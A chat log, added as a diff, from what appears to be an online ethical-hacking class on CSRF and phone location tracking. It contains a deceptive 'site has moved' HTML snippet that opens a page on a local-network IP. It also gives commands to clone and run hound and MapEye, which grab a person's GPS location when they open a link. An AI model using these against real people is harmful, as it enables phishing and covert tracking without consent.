@@ -1,0 +1,83 @@
+00:24:38	Akshay Bide:	1
+00:39:27	Akshay Bide:	1
+00:39:28	subhani shaik:	can we use it for any website?
+00:40:46	HS Trainer:	csrf attack  works under following ruleold passwordscaptcha is missing2nd factor authentication
+00:40:55	subhani shaik:	For finding website without all of these...🤣
+00:41:40	subhani shaik:	Ok sir
+00:42:25	Prateeksha Hugar:	yes sir please
+00:42:30	Mohammed Misbahuddin:	lest continue the class sir
+00:42:37	Akshay Bide:	go with new chapter sir
+00:42:58	Mohammed Misbahuddin:	will take last 15 min as discussion
+00:43:19	HS Trainer:	Replying to "yes sir please"
+
+are you also asking to proceed with new chapter or asking for mock test answers
+00:43:45	Prateeksha Hugar:	Replying to "yes sir please"
+
+mock test answers
+00:44:59	HS Trainer:	Replying to "yes sir please"
+
+sure I will explain today. let me 1st ccomplete chapter mobile hacking
+00:45:06	Prateeksha Hugar:	Replying to "yes sir please"
+
+its okay sir we could do it later as everyone is suggesting
+00:45:08	Prateeksha Hugar:	Replying to "yes sir please"
+
+okay sir
+00:45:19	HS Trainer:	<script>function a(){a= window.open("http://192.168.0.185/index2.html", "iframe", "");}</script><a href="https://www.google.com" onclick="t=setTimeout('a()', 2000);" target="iframe"><h1>The site https://www.google.com has moved, click here to go to the new location.</h1></a>
+00:47:16	Akshay Bide:	Thats impossible
+00:50:17	Akshay Bide:	without smartphone
+00:53:36	Mohammed Misbahuddin:	1
+00:53:51	Prateeksha Hugar:	got it sir
+00:53:59	HS Trainer:	https://github.com/techchipnet/hound
+01:04:17	Akshay Bide:	Sir bymistake i clicked a ctrl c.....how to start again? I lost that generated link
+01:04:59	Akshay Bide:	Yeah I tried that one
+01:04:59	HS Trainer:	Chapter 17 Mobile Hacking:Practical 1:Tracking gps location of iPhone / android / system using hound open terminal and type:git clone https://github.com/techchipnet/hound.gitcd houndsudo bash hound.sh
+01:05:10	Akshay Bide:	It is not generating again
+01:06:06	Akshay Bide:	Getting an error called "Direct link is not generating"
+01:06:42	Akshay Bide:	I am praticing on other laptop sir
+01:06:50	Akshay Bide:	I will talk to deekshith
+01:06:59	Akshay Bide:	shit
+01:07:07	Akshay Bide:	okay sir
+01:07:23	Mohammed Misbahuddin:	ir same issue
+01:07:26	Mohammed Misbahuddin:	sir
+01:08:37	Akshay Bide:	okay Sir I think there is something issue with my network then
+01:09:49	Akshay Bide:	Yeah it is working now
+01:10:23	Akshay Bide:	try is 2 to 3 times misbah i think it will work
+01:11:18	Akshay Bide:	Sir I have one doubt regarding a Session Hijacking can I ask now or end of the class?
+01:11:40	HS Trainer:	ask now
+01:11:58	Akshay Bide:	can I unmute it
+01:12:13	HS Trainer:	Replying to "can I unmute it"
+
+yes
+01:13:45	Akshay Bide:	I am facing newtwork issue I think sir
+01:13:54	Akshay Bide:	Sure sir I will ask at the end of the session
+01:16:13	HS Trainer:	https://github.com/bhikandeshmukh/MapEye
+01:17:06	HS Trainer:	git clone https://github.com/bhikandeshmukh/MapEye.git
+01:18:15	Akshay Bide:	Noo
+01:18:24	Srividya Poshala:	no
+01:18:38	Akshay Bide:	forgot🤪
+01:24:40	Akshay Bide:	502
+01:26:02	Mohammed Misbahuddin:	sir does the location get updated with the same link or victim has to open the link everytime to get the exact location
+01:26:40	Akshay Bide:	I tried 6 times and I am getting same error sir😞
+01:26:41	Mohammed Misbahuddin:	okay sir
+01:27:33	Akshay Bide:	Nooo
+01:28:06	Akshay Bide:	superb now it is working
+01:28:10	HS Trainer:	https://66563083df11bfe5b9f3b33a4eb308a8.serveo.net
+01:29:00	Mohammed Misbahuddin:	its me
+01:29:17	Mohammed Misbahuddin:	That's My home town
+01:30:01	Mohammed Misbahuddin:	exactly not even a inch different
+01:30:14	Akshay Bide:	Reacted to "exactly not even a..." with 😂
+01:30:41	Akshay Bide:	1
+01:30:48	Srividya Poshala:	yes
+01:31:13	HS Trainer:	Practical 2:GPS location tracking using mapeyeopen terminal and type:git clone https://github.com/bhikandeshmukh/MapEye.gitsudo python3 mapeye.py
+01:37:24	Akshay Bide:	tommorrow is raksha bandhan
+01:38:09	Mohammed Misbahuddin:	monday
+01:38:27	Akshay Bide:	In north side tommorrow
+01:45:51	Mohammed Misbahuddin:	how to close sir
+01:46:02	Mohammed Misbahuddin:	browser
+01:46:27	Mohammed Misbahuddin:	okay
+01:59:06	Srividya Poshala:	1
+01:59:11	Akshay Bide:	1
+01:59:30	HS Trainer:	break for 10 minutes
+02:00:55	HS Trainer:	break for 10 minutes
+02:56:52	Akshay Bide:	sir I have one
